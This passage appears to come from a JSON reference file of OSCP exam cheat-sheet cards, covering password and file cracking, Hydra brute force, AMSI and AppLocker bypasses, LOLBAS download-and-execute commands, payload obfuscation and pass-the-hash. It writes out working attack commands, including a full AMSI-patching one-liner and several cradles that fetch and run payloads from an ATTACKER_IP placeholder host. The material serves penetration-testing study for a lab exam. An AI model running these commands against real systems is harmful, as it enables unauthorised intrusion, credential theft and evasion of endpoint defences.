+    "url": "https://medium.com/@drenfermo/linux-for-oscp-and-beyond-iv-compress-view-uncompress-and-crack-compressed-files-in-linux-ade6935806fb"
+   },
+   {
+    "label": "How to Use Hashcat",
+    "url": "https://www.stationx.net/how-to-use-hashcat/"
+   },
+   {
+    "label": "Beginner's Guide to John the Ripper",
+    "url": "https://www.hackingarticles.in/beginner-guide-john-the-ripper-part-1/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Work through cracking in escalating cost order, so you stop at the right point instead of brute forcing blindly.",
+  "env": "kali",
+  "expected": "Each step either prints the plaintext after the hash or ends \"Exhausted\". The steps get slower in order, and the later ones are where you start watching the estimated time rather than waiting for them.",
+  "interpretation": "<MODE> is a placeholder you fill in from the hash identification step — leaving it literal is an error, not a token the app substitutes. The point of the ordering is that each step costs much more than the one before it, so run them in order and read the estimated completion time rather than letting a run sit. Step 3 is the step people skip and the one that actually wins on exam machines, because a password built from the company name is not in any public wordlist but is trivially derived from the target's own web pages. The honest limit: none of this promises a crack. If steps 1 to 4 have all come back exhausted on a fast mode, the password is not in reach of a wordlist and you should be looking for the credential somewhere else — a config file, a share, a pass-the-hash path — instead of escalating the keyspace further. A slow hash (bcrypt, sha512crypt) changes the arithmetic completely: on those, step 1 may be the only step you can afford.",
+  "alternatives": [
+   {
+    "cmd": "john --wordlist=combined.txt --rules=All hash.txt",
+    "explanation": "Step 5: John with its full rule set on a combined list — the most expensive option, and the point at which to ask whether this hash is meant to be cracked",
+    "note": "If step 5 is where you are, consider that the intended path may be pass-the-hash or a credential from somewhere else entirely."
+   }
+  ]
+ },
+ {
+  "id": "v3-pwd-files",
+  "phase": "Reference: Password Cracking",
+  "title": "Cracking files (*2john) — SSH keys, KeePass, zip, office, pdf, shadow",
+  "description": "When the secret is inside a FILE — an encrypted SSH key, a KeePass DB, a password-protected zip/office/pdf, or /etc/shadow — you can't hash it directly. Convert it with the matching *2john tool, then crack with john (it auto-detects the format — no --format needed). A cracked SSH passphrase or KeePass master routinely unlocks the next box.",
+  "commands": [
+   {
+    "cmd": "ssh2john id_rsa > ssh.hash && john ssh.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Encrypted SSH private key to passphrase. Then log in with it: chmod 600 id_rsa, then ssh -i id_rsa user@$IP"
+   },
+   {
+    "cmd": "john <file>.hash --show",
+    "explanation": "Read the result back out of john's pot. Also how you find out that you already cracked this hash on an earlier run"
+   }
+  ],
+  "tools": [
+   {
+    "label": "John the Ripper",
+    "url": "https://github.com/openwall/john"
+   }
+  ],
+  "guides": [
+   {
+    "title": "Use john, not hashcat, for *2john output",
+    "text": "The *2john tools emit a john-format hash and john auto-detects the type — no --format needed. hashcat CAN crack these too but the modes vary and are finicky (SSH 22911+, KeePass 13400, zip 13600/17200+, office 9400+, pdf 10500+). Stick with john here. Retrieve any result with john <file> --show."
+   },
+   {
+    "title": "Where these files turn up",
+    "text": "id_rsa in a .ssh dir or a backup/share, .kdbx in a user's Documents, a zip/docx/pdf as a mail attachment or on a file share, /etc/shadow once you're root. Always grep shares and home dirs for id_rsa / *.kdbx / *.zip / *.bak."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Turn a secret that lives inside a file — an SSH key, a KeePass database, an archive, an Office document, a PDF, /etc/shadow — into a hash john can attack.",
+  "env": "kali",
+  "interpretation": "All of these follow one shape: convert on Kali with the matching *2john tool, then crack with john, which auto-detects the format — no --format needed, and this is the case where john is the right tool rather than hashcat. Two failure modes account for most wasted time. First, if the file is not actually encrypted there is nothing to crack: an SSH key with no passphrase produces no usable hash, and the answer is to just use the key. Second, a second run that reports \"No password hashes left to crack\" does not mean failure — it means this hash is already in ~/.john/john.pot from an earlier attempt, and --show retrieves it. Treat a cracked passphrase as a lateral-movement result rather than an end in itself: an SSH key passphrase gets you a shell, and a KeePass master password usually unlocks several further credentials, which is why these files are worth hunting for on every share and in every home directory.",
+  "alternatives": [
+   {
+    "cmd": "keepass2john Database.kdbx > keepass.hash && john keepass.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "KeePass .kdbx master password. Opening the database with keepassxc then gives you every credential stored inside it, which is usually the real prize"
+   },
+   {
+    "cmd": "zip2john secret.zip > zip.hash && john zip.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Password-protected archive. The same pattern applies to 7z2john and rar2john"
+   },
+   {
+    "cmd": "office2john report.docx > office.hash && john office.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Password-protected Word, Excel or PowerPoint"
+   },
+   {
+    "cmd": "pdf2john protected.pdf > pdf.hash && john pdf.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Password-protected PDF"
+   },
+   {
+    "cmd": "unshadow /etc/passwd /etc/shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Linux shadow, once you are root: merge passwd and shadow so john can see the username alongside the hash",
+    "note": "Reading /etc/shadow needs root on the target. Copy both files back to Kali and run unshadow there."
+   }
+  ]
+ },
+ {
+  "id": "v3-pwd-4",
+  "phase": "Reference: Password Cracking",
+  "title": "Online brute force — hydra & medusa",
+  "description": "Online brute force for services that require network login. Always check lockout policy first. Keep threads LOW to avoid lockouts and detection.",
+  "commands": [
+   {
+    "cmd": "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4",
+    "explanation": "SSH, four threads. Low thread counts are about not tripping lockout or rate limiting, not politeness"
+   },
+   {
+    "cmd": "hydra -l admin -P passwords.txt $IP http-post-form '/login:username=^USER^&password=^PASS^:F=Invalid' -t 10",
+    "explanation": "HTTP POST form. The field names and the failure string must be copied from a real failed login on this target, not reused from this template"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "THC-Hydra",
+    "url": "https://github.com/vanhauser-thc/thc-hydra"
+   },
+   {
+    "label": "Medusa",
+    "url": "https://github.com/jmk-foofus/medusa"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "SecLists",
+    "url": "https://github.com/danielmiessler/SecLists"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Hydra Password Cracking Tutorial",
+    "url": "https://www.techtarget.com/cybersecurity/tutorial/Hydra-password-cracking-tool-How-to-download-and-use-it-for-good"
+   },
+   {
+    "label": "Medusa Multi-Protocol Brute Force",
+    "url": "https://www.freecodecamp.org/news/how-to-use-medusa-for-fast-multi-protocol-brute-force-attacks-security-tutorial/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Attack a network login service when you have no hash to crack offline, without locking out the account you need.",
+  "env": "kali",
+  "expected": "hydra prints a progress line with attempts per task and, on a hit, a green [port][service] host: login: ... password: ... line. On a dead or filtered port it prints a connection error for every task instead, which is a configuration result rather than a password result.",
+  "interpretation": "The thing to establish before any of this is whether the account can lock out, because on a domain account a rockyou run will lock it and cost you the credential you already had. The practical rule is the opposite of offline cracking: online, go wide and shallow — a handful of likely passwords against many usernames — rather than deep against one account. For the HTTP form, the failure string is the entire configuration: hydra decides success by the absence of that string, so if you copy the template's \"Invalid\" without checking what the app actually returns, every attempt looks like a hit. Submit one wrong login by hand first and read the response. Also expect throughput to be the limiting factor: rockyou over a network service will not finish, so a run that is still going after a few minutes is telling you to change the approach rather than to wait. Repeated connection errors on every task mean the port or the service is the problem, not the password list.",
+  "alternatives": [
+   {
+    "cmd": "hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://$IP",
+    "explanation": "FTP, with hydra's default thread count"
+   },
+   {
+    "cmd": "hydra -l admin -P passwords.txt rdp://$IP -t 1",
+    "explanation": "RDP, single thread. Slow enough that it is rarely the right use of exam time",
+    "note": "RDP brute forcing is slow and noisy. Prefer a validated credential and xfreerdp."
+   },
+   {
+    "cmd": "medusa -h $IP -u admin -P passwords.txt -M ssh -t 4",
+    "explanation": "Medusa, which sometimes handles a protocol more gracefully than hydra does"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-5",
+  "phase": "Reference: AV Evasion",
+  "title": "Basic AV bypass techniques",
+  "description": "Some exam machines may have basic AV. Simple techniques work: compile from source, in-memory execution, less-detected tools.",
+  "commands": [
+   {
+    "cmd": "x86_64-w64-mingw32-gcc shell.c -o shell.exe -lws2_32",
+    "explanation": "Compile on Kali for Windows. A binary you compiled yourself has no published hash and no signature of its own"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/script.ps1')\"",
+    "explanation": "Runs on the Windows target. Pulls a script from your Kali and runs it without writing it to disk"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AV Bypass",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/av-bypass.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Veil",
+    "url": "https://github.com/Veil-Framework/Veil"
+   },
+   {
+    "label": "Donut",
+    "url": "https://github.com/TheWover/donut"
+   },
+   {
+    "label": "Invoke-Obfuscation",
+    "url": "https://github.com/danielbohannon/Invoke-Obfuscation"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AMSI Bypass Methods",
+    "url": "https://pentestlaboratories.com/2021/05/17/amsi-bypass-methods/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get code to run on a host with antivirus by not handing it a file it already has a signature for.",
+  "env": "kali",
+  "interpretation": "Be precise about what this buys you. Compiling your own binary defeats hash-based and signature-based detection of a known file, which is why a freshly compiled exploit often runs where the same exploit downloaded as an EXE is removed on arrival. It does not defeat behavioural detection, and running a script from memory does not avoid AMSI, which sees the script content regardless of where it came from. Nothing on this card should be assumed to work against a current, fully updated Defender — treat them as techniques that help against basic or dated antivirus, which is what you are more likely to meet in a lab. The practical consequence is a decision rule: if a payload dies instantly and nothing reaches your listener, assume the file was quarantined, and change technique rather than re-encoding the same payload and trying again. Cross-compiling also has a mundane failure mode worth knowing — the wrong architecture or a missing -l library gives you a binary that fails on the target for reasons that have nothing to do with antivirus.",
+  "alternatives": [
+   {
+    "cmd": "mcs /out:shell.exe shell.cs",
+    "explanation": "Compile C# on Kali. Same reasoning as the C route",
+    "note": "mcs is not installed on a default Kali — it comes with mono-devel."
+   },
+   {
+    "cmd": "python3 -m http.server 80",
+    "explanation": "Runs on KALI. Serves the script or binary the target downloads"
+   }
+  ],
+  "install": "mcs (the C# compiler) is not present on a stock Kali: sudo apt install mono-devel."
+ },
+ {
+  "id": "v3-ref-5a",
+  "phase": "Reference: AV Evasion",
+  "title": "AMSI bypass for PowerShell",
+  "description": "AMSI (Antimalware Scan Interface) blocks malicious PowerShell scripts. Bypass it before running tools like PowerView or Rubeus in-memory.",
+  "commands": [
+   {
+    "cmd": "$a=[Ref].Assembly.GetTypes();ForEach($b in $a){if($b.Name -like '*iUtils'){$c=$b}};$d=$c.GetFields('NonPublic,Static');ForEach($e in $d){if($e.Name -like '*Context'){$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1)",
+    "explanation": "Paste this into the PowerShell session BEFORE you load PowerView, Rubeus or anything similar. It patches the AMSI state in this process only"
+   },
+   {
+    "cmd": "powershell -ep bypass -nop -c \"IEX(IWR http://ATTACKER_IP/amsi-bypass.ps1 -UseBasicParsing)\"",
+    "explanation": "Load a bypass script from your Kali, with the execution policy flag out of the way"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AV Bypass",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/av-bypass.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Amsi-Bypass-Powershell",
+    "url": "https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell"
+   },
+   {
+    "label": "Invoke-Obfuscation",
+    "url": "https://github.com/danielbohannon/Invoke-Obfuscation"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AMSI Bypass Methods",
+    "url": "https://pentestlaboratories.com/2021/05/17/amsi-bypass-methods/"
+   },
+   {
+    "label": "AMSI Bypass Patching Technique",
+    "url": "https://www.cyberark.com/threat-research-blog/amsi-bypass-patching-technique/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Stop AMSI from inspecting the PowerShell you are about to load, within the current process.",
+  "env": "windows",
+  "expected": "A successful bypass prints nothing at all — the sign that it worked is that the next IEX of a tool loads without complaint. A failure is loud: \"This script contains malicious content and has been blocked by your antivirus software\", which is AMSI, and it means the bypass itself was caught.",
+  "interpretation": "Two distinctions do most of the work here. First, -ep bypass is execution policy, not antivirus: execution policy is a user convenience setting and bypassing it does nothing whatsoever about AMSI, so do not read a successful -ep bypass as evidence that scanning is off. Second, a bypass applies to the process it ran in, so a new powershell.exe needs the bypass again, and loading your tool in a different session than the one you patched is the usual reason a tool that \"worked\" then gets blocked. Be measured about effectiveness: these one-liners are public, which means their text is itself a detection signature, and against an up-to-date Defender the published versions are expected to fail. They remain useful on lab and older hosts, where renaming the variables is often enough. If AMSI blocks the bypass itself, the way forward is a different technique or a tool that does not go through PowerShell at all, not a third attempt at the same string.",
+  "alternatives": [
+   {
+    "cmd": "S`eT-It`em ( 'V'+'aR' + 'IA' + ('blE:1teleporting') + 'q2' ) ([TYpE]( \"{1}{0}\" -f'F','re' ) )",
+    "explanation": "A string-obfuscated variant of the same idea, for when the plain text of the first one is itself detected",
+    "note": "Obfuscation of this kind buys time against exact-string matching and nothing more."
+   },
+   {
+    "cmd": "[System.Net.ServicePointManager]::ServerCertificateValidationCallback={$true}; IEX(New-Object Net.WebClient).DownloadString('https://ATTACKER_IP/bypass.ps1')",
+    "explanation": "Fetch a bypass over HTTPS, accepting your self-signed certificate",
+    "note": "The certificate callback line is what stops a self-signed HTTPS server from failing the download; it has nothing to do with AMSI."
+   }
+  ]
+ },
+ {
+  "id": "v3-av-0",
+  "phase": "Reference: AV Evasion",
+  "title": "LOLBAS — Living Off the Land Binaries (Windows)",
+  "description": "Legitimate Windows binaries that can download files, execute code, or bypass restrictions. No need to upload tools — these are already on the target.",
+  "commands": [
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/payload.exe C:\\Windows\\Temp\\payload.exe",
+    "explanation": "certutil as a downloader. Present on every Windows version, which is why it is the first thing to try"
+   },
+   {
+    "cmd": "mshta http://ATTACKER_IP/payload.hta",
+    "explanation": "mshta executing an HTA straight from a URL"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AV Bypass",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/av-bypass.html"
+   },
+   {
+    "label": "PayloadsAllTheThings – AV Bypass",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20AMSI%20Bypass.md"
+   }
+  ],
+  "tools": [
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows Exploitation: mshta",
+    "url": "https://www.hackingarticles.in/windows-exploitation-mshta/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Use a binary already present on the host to download or execute, so you never have to install a tool of your own.",
+  "env": "windows",
+  "expected": "certutil prints \"CertUtil: -URLCache command completed successfully\" and leaves the file at the path you specified. The execution-oriented ones usually print nothing, so your HTTP server log and your listener are the only evidence of whether the target fetched and ran the payload.",
+  "interpretation": "The value of these is availability, not stealth: they are signed Microsoft binaries that already exist on the host, so nothing has to be installed and path-based restrictions often permit them. Claims that a given one bypasses AppLocker come from specific default rule sets and older builds, so verify on the host in front of you rather than assuming. Structurally they split in two: certutil and msiexec move a file, while mshta, regsvr32, rundll32 and InstallUtil execute content you must be hosting — and for the second group your Kali web server log is the fastest way to tell whether the target ever reached you. The split matters for triage. If your server shows no request, the problem is egress or the URL. If it shows the request but nothing reaches your listener, the payload ran and was stopped, or it ran and crashed, and the answer is a different payload rather than a different LOLBAS.",
+  "alternatives": [
+   {
+    "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP/payload.sct scrobj.dll",
+    "explanation": "regsvr32 fetching and running a remote scriptlet",
+    "note": "The quoting and the trailing scrobj.dll are both required; it fails quietly if either is wrong."
+   },
+   {
+    "cmd": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\";document.write();h=new%20ActiveXObject(\"WScript.Shell\").Run(\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP/script.ps1)\")",
+    "explanation": "rundll32 executing JavaScript that launches a PowerShell cradle",
+    "note": "Long, heavily quoted and easily mangled in transit. Try it from a file rather than pasted through another layer."
+   },
+   {
+    "cmd": "msiexec /q /i http://ATTACKER_IP/evil.msi",
+    "explanation": "msiexec installing an MSI from a URL, silently",
+    "note": "Needs outbound HTTP from the target to your server, which a proxy or egress filter may not allow."
+   },
+   {
+    "cmd": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U C:\\Windows\\Temp\\payload.exe",
+    "explanation": "InstallUtil running a .NET assembly through the installer uninstall path",
+    "note": "The hardcoded Framework64 v4.0.30319 path does not exist on every host — check the directory before relying on it."
+   }
+  ]
+ },
+ {
+  "id": "v3-av-1",
+  "phase": "Reference: AV Evasion",
+  "title": "AppLocker bypass techniques",
+  "description": "AppLocker restricts which executables can run. Bypass by executing from trusted paths, using .NET utilities, or PowerShell constrained language escape.",
+  "commands": [
+   {
+    "cmd": "$ExecutionContext.SessionState.LanguageMode",
+    "explanation": "Ask first. FullLanguage means you are not constrained and most of this card is unnecessary; ConstrainedLanguage is what blocks the usual tooling"
+   },
+   {
+    "cmd": "copy payload.exe C:\\Windows\\Tasks\\payload.exe && C:\\Windows\\Tasks\\payload.exe",
+    "explanation": "Execute from a writable directory inside an allowed path. This only helps against a path-based rule"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AMSI Bypass",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/basic-powershell-for-pentesters/index.html"
+   },
+   {
+    "label": "AMSI Bypass Collection",
+    "url": "https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell"
+   }
+  ],
+  "tools": [
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AppLocker Bypass Techniques w/ LOLBAS",
+    "url": "https://r3dlevy.github.io/blog/evading-windows-security-a-list-of-applocker-bypass-techniques-with-lolbas"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Find out what is actually restricting you — application whitelisting or PowerShell language mode — and then work within the gap it leaves.",
+  "env": "windows",
+  "expected": "$ExecutionContext.SessionState.LanguageMode prints FullLanguage, ConstrainedLanguage or RestrictedLanguage. A blocked execution under AppLocker gives \"This program is blocked by group policy\" or a similar policy message, which is distinguishable from an access-denied or file-not-found error.",
+  "interpretation": "Check the language mode before anything else, because it tells you whether you have a problem at all. ConstrainedLanguage is what stops the reflection-heavy tooling from running, and it is enforced separately from AppLocker, so the two can be present in any combination. Then match the technique to the rule type, since that is what determines whether anything here can work: a path rule falls to a writable directory inside an allowed path, a publisher or hash rule does not care where the file lives and none of the copy-and-rename tricks touch it. Read the error text rather than guessing — a policy block reads differently from an access denied, and conflating them sends you after the wrong problem. Two of these are worth honest expectations: the PowerShell v2 downgrade depends on components that are simply not installed on a current Windows, and renaming cmd.exe only works against the narrowest kind of rule. Reach for MSBuild when a signed binary has to do the executing, and accept that on a well-configured host the way forward may be a different user or a service account rather than a bypass.",
+  "alternatives": [
+   {
+    "cmd": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe payload.csproj",
+    "explanation": "MSBuild compiling and running inline C# from a .csproj you supply — a signed Microsoft binary doing the execution",
+    "note": "You have to supply the .csproj with the payload inside it, and MSBuild has to exist on the host."
+   },
+   {
+    "cmd": "powershell -version 2 -c 'IEX(New-Object Net.WebClient).DownloadString(\"http://ATTACKER_IP/script.ps1\")'",
+    "explanation": "PowerShell v2 downgrade, which predates constrained language mode",
+    "note": "Requires the PowerShell 2 engine and .NET 2.0, both absent from modern patched Windows. Historical on current systems."
+   },
+   {
+    "cmd": "copy C:\\Windows\\System32\\cmd.exe C:\\Windows\\Tasks\\svchost.exe && C:\\Windows\\Tasks\\svchost.exe",
+    "explanation": "Give a copy of cmd.exe an allowed name in an allowed path",
+    "note": "Defeats a name or path rule only. A publisher or hash rule is unaffected."
+   }
+  ]
+ },
+ {
+  "id": "v3-av-2",
+  "phase": "Reference: AV Evasion",
+  "title": "Obfuscation techniques for evasion",
+  "description": "When AV catches your payload or script, simple obfuscation can bypass signature-based detection. On the OSCP, basic techniques are usually enough.",
+  "commands": [
+   {
+    "cmd": "echo -n 'IEX(command here)' | iconv -t UTF-16LE | base64 -w0",
+    "explanation": "Build the -EncodedCommand string on Kali. The encoding must be UTF-16LE then base64, and -w0 keeps it on one line"
+   },
+   {
+    "cmd": "powershell -ep bypass -enc <BASE64_STRING>",
+    "explanation": "Runs on the Windows target. Executes the encoded command, which gets quoting and simple string matching out of the way"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AppLocker Bypass",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/authentication-credentials-uac-and-efs/uac-user-account-control.html"
+   },
+   {
+    "label": "LOLBAS – AppLocker Bypass",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Invoke-Obfuscation",
+    "url": "https://github.com/danielbohannon/Invoke-Obfuscation"
+   },
+   {
+    "label": "Donut",
+    "url": "https://github.com/TheWover/donut"
+   },
+   {
+    "label": "CyberChef",
+    "url": "https://github.com/gchq/CyberChef"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AMSI Bypass Patching Technique",
+    "url": "https://www.cyberark.com/threat-research-blog/amsi-bypass-patching-technique/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Change the shape of a payload or a known tool enough to get past a plain string signature.",
+  "env": "kali",
+  "expected": "The encode step prints one long base64 string. A payload that survives runs normally; one that does not is usually removed or blocked before it produces any output at all, so an immediate return with no error and no callback is the signature of a block rather than of a syntax problem.",
+  "interpretation": "The single most useful thing -EncodedCommand does is remove quoting from the equation: a PowerShell one-liner full of quotes, pipes and ampersands that gets mangled by cmd.exe, a web parameter or a scheduled task will survive as a single base64 blob. Treat its antivirus value as secondary, because AMSI sees the script after decoding. The same applies to concatenation and find-and-replace: they defeat exact-string signatures and nothing more, so a well-known tool will still be caught on a current host no matter what you call its functions. Compiling from source is the strongest option here for the same reason as on the basic bypass card — there is no published binary to match — but it still does not address behaviour. Do not assume any of this defeats an up-to-date Defender; what it reliably does is get you past dated signature-based antivirus and past your own delivery problems. If a payload keeps dying, change the technique rather than adding another layer of encoding to the same one.",
+  "alternatives": [
+   {
+    "cmd": "$s='Invoke'+'-Mimikatz'; IEX \"$s\"",
+    "explanation": "Split a known-bad function name so the literal string never appears in the script"
+   },
+   {
+    "cmd": "sed -i 's/Invoke-Mimikatz/Invoke-Cats/g; s/DumpCreds/GetCats/g' script.ps1",
+    "explanation": "Rename the signature strings inside a known tool before you transfer it",
+    "note": "Renaming the obvious strings in a well-known tool rarely defeats current detection, which looks at more than function names."
+   },
+   {
+    "cmd": "x86_64-w64-mingw32-gcc -o shell.exe shell.c -lws2_32 -s",
+    "explanation": "Compile your own binary from C with the symbols stripped, so there is no published signature to match"
+   }
+  ]
+ },
+ {
+  "id": "v3-av-3",
+  "phase": "Reference: AV Evasion",
+  "title": "Process injection & migration basics",
+  "description": "Running inside a legitimate process helps avoid detection. On the OSCP, this is mainly useful with Meterpreter on your one allowed machine.",
+  "commands": [
+   {
+    "cmd": "powershell -ep bypass -c \"[System.Reflection.Assembly]::Load([System.IO.File]::ReadAllBytes('C:\\Windows\\Temp\\tool.exe')).EntryPoint.Invoke($null,@())\"",
+    "explanation": "Load a .NET assembly into the running PowerShell process and call its entry point — no new process is created"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Payload Obfuscation",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/av-bypass.html"
+   },
+   {
+    "label": "Obfuscation Techniques",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20AMSI%20Bypass.md"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Donut",
+    "url": "https://github.com/TheWover/donut"
+   },
+   {
+    "label": "Metasploit Framework",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   },
+   {
+    "label": "Sliver C2",
+    "url": "https://github.com/BishopFox/sliver"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Run code inside an existing process rather than a new one, and know how little of this is actually needed on the OSCP.",
+  "env": "windows",
+  "expected": "A successful assembly load produces the tool's own output in your PowerShell session with no new process in the process list. Failures are specific and readable: a non-.NET binary gives a bad-image or format error, and an entry point expecting arguments gives a parameter-count exception.",
+  "interpretation": "Set expectations by context. On the OSCP, process migration matters mainly for keeping a Meterpreter session alive on the one machine where you have chosen to spend Metasploit, and those three commands are Meterpreter commands — typing them in a normal shell does nothing. The reflective assembly load is the one line here you can use anywhere, and its real benefit is practical rather than evasive: no new process appears, and the tool's output comes back in your current session. Be accurate about what it is not — the file is read from disk, so it is not fileless, and in-memory .NET loads are themselves subject to scanning, so this is not a reliable way around antivirus. Its two failure modes are worth memorising because they are easy to misread as detection: a native (non-.NET) executable cannot be loaded this way at all, and an entry point that expects command-line arguments throws on an empty invocation.",
+  "alternatives": [
+   {
+    "cmd": "migrate '<PID>'",
+    "explanation": "Meterpreter only: move the session into another process. svchost.exe or explorer.exe for stability",
+    "note": "Meterpreter means msfconsole, which is your one allowed Metasploit machine. Spend it deliberately."
+   },
+   {
+    "cmd": "ps aux",
+    "explanation": "Meterpreter only: list processes to pick a migration target",
+    "note": "Same restriction — this is a Meterpreter command, not a shell command."
+   },
+   {
+    "cmd": "execute -H -f notepad.exe && migrate '<NEW_PID>'",
+    "explanation": "Meterpreter only: spawn a hidden notepad and migrate into it, which is the usual way to get off a dying process",
+    "note": "Same restriction."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-hashformats",
+  "phase": "Reference: Hash Formats",
+  "title": "Hash format cheat sheet — identify, crack, or pass",
+  "description": "Interactive reference for every OSCP hash type: NTLM, DCC2, Net-NTLMv2, Kerberoast, AS-REP, Linux shadow, credman. Covers format identification, PtH rules, and all john/hashcat commands.",
+  "commands": [
+   {
+    "cmd": "hashid2 '<HASH>'",
+    "explanation": "Start here: hashid2 names the format, the -m mode and whether to crack or pass. Treat the answer as a hint and confirm against the prefix table in the guides",
+    "note": "hashid2 prints coloured text — do NOT redirect it into a hash file. Use hashid2 -c '<hash>' to identify and crack in one shot; it writes the raw hash file itself."
+   },
+   {
+    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt --force",
+    "explanation": "Crack an NT hash. Check first whether you can simply authenticate with it instead of cracking it"
+   },
+   {
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "explanation": "Authenticate with the hash instead of cracking it - the biggest time saving on this card, and only NTLM works this way"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hash Format Reference — full interactive cheat sheet",
+    "url": "https://claude.ai/artifact/RqCuPAD7DEThw8bKorjRPG"
+   },
+   {
+    "label": "hashcat example hashes (official)",
+    "url": "https://hashcat.net/wiki/doku.php?id=example_hashes"
+   },
+   {
+    "label": "john sample hashes",
+    "url": "https://openwall.info/wiki/john/sample-hashes"
+   }
+  ],
+  "tools": [
+   "hashcat",
+   "john",
+   "hashid"
+  ],
+  "guides": [
+   {
+    "title": "Can I PtH or must I crack?",
+    "text": "PtH: NTLM only (32 hex chars from SAM/secretsdump/mimikatz). Must crack: DCC2, Kerberoast, AS-REP, shadow. Relay: Net-NTLMv2 (if SMB signing off). Plaintext: credman/wdigest — use immediately."
+   },
+   {
+    "title": "Quick format ID",
+    "text": "32 hex chars = NTLM. $DCC2$ or user:hash with 3+ colons = DCC2. user::DOMAIN:... = Net-NTLMv2. $krb5tgs$ = Kerberoast. $krb5asrep$ = AS-REP. $6$ = SHA-512 shadow."
+   },
+   {
+    "title": "Atlas auto-fills hashes from Loot",
+    "text": "Store an NTLM hash as a credential in Loot. Set it as active cred — every command in Atlas auto-converts: -p becomes -H, impacket gets -hashes :NT. No manual editing needed."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Identify what kind of hash you are holding before you spend exam hours on it, and decide whether to crack it, pass it, relay it, or use it as-is.",
+  "env": "kali",
+  "interpretation": "Identification first, because the expensive mistake here is hours of cracking in the wrong mode against a hash that was never going to fall. The prefix table in the guides on this card is more reliable than any automatic identifier: automatic identification returns several candidates for the same string and ranks them by nothing you can verify, so use it as a hint and confirm by shape. Then decide the category rather than reaching for a wordlist. NTLM hashes can be used directly for authentication, so cracking them is often unnecessary - that is the single biggest time saving on this card. Cached domain credentials, Kerberos service tickets, AS-REP material and Linux shadow hashes must be cracked. Captured network authentication can sometimes be relayed instead of cracked, but only where SMB signing is off on the target, so check that before setting a relay up. Plaintext recovered from memory is usable immediately and needs nothing. Watch the feedback your cracker gives you. A wrong mode usually shows up as a line-length or separator error rather than as a wrong answer, which is useful; what is not useful is a run that starts cleanly and exhausts the wordlist because the mode was plausible but wrong. --force suppresses the warnings that would have told you the setup is unsound, so if a run behaves oddly, remove it before trusting the result. Cached domain credentials are deliberately slow by design, so a 